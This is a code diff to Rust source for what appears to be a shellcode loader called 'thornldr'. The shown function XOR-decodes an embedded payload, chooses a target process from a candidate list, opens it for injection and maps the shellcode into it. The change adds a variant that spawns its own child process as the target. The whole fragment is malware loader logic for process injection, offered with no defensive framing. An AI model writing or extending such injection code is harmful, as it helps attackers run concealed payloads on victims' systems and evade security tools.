@@ -172,19 +172,24 @@ unsafe fn run() -> ! {
     // Apply the thornldr XOR decoder patch in place on the plaintext region.
     let sc_len = apply_thornldr_decoder(&mut file_buf[start..start + pt_len]);
 
-    // Pick a target process.
-    let cand = config::candidates();
-    let pid = match enum_procs::pick_target(cand) {
-        Some(p) => p,
-        None => exit_process(0),
-    };
-    let hproc = match enum_procs::open_for_inject(pid) {
-        Some(h) => h,
-        None => exit_process(0),
+    // Pick a target process — skipped when the inject variant spawns its own child.
+    let (pid, hproc) = if inject::SPAWNS_OWN_TARGET {
+        (0u32, core::ptr::null_mut())
+    } else {
+        let cand = config::candidates();
+        let p = match enum_procs::pick_target(cand) {
+            Some(p) => p,
+            None => exit_process(0),
+        };
+        let h = match enum_procs::open_for_inject(p) {
+            Some(h) => h,
+            None => exit_process(0),
+        };
+        (p, h)
     };
 
-    let _ok = inject::section_map_inject(hproc, &file_buf[start..start + sc_len]);
-    enum_procs::close_handle(hproc);
+    let _ok = inject::run(pid, hproc, &file_buf[start..start + sc_len]);
+    if !hproc.is_null() { enum_procs::close_handle(hproc); }
 
     exit_process(0)
 }
